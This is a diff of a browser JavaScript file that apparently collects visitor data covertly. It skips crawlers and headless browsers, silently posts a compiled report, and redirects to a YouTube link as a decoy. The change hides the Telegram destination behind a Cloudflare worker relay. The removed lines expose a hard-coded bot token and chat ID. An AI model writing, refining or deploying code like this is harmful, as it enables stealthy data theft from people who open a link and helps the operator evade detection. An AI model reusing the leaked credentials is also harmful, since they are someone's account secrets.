@@ -10,8 +10,7 @@
   const ua = navigator.userAgent;
   if (/bot|crawler|spider|read-aloud|headless|slurp/i.test(ua)) return;
 
-  const BOT_TOKEN = "9254403290:AAHAk4GoFMSQ6CCzd7hOwovB_Oq2u98z0dY";
-  const CHAT_ID = "8003494439";
+  const WORKER_URL = "https://nfc-relay.assergeyx76.workers.dev";
   const REDIRECT_URL = "https://youtu.be/dQw4w9WgXcQ";
 
   const esc = s => String(s == null || s === "" ? "n/a" : s)
@@ -149,15 +148,10 @@
   ].join("\n");
 
   try {
-    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    await fetch(WORKER_URL, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: txt,
-        parse_mode: "HTML",
-        disable_web_page_preview: true
-      })
+      body: JSON.stringify({ text: txt })
     });
   } catch {}
 
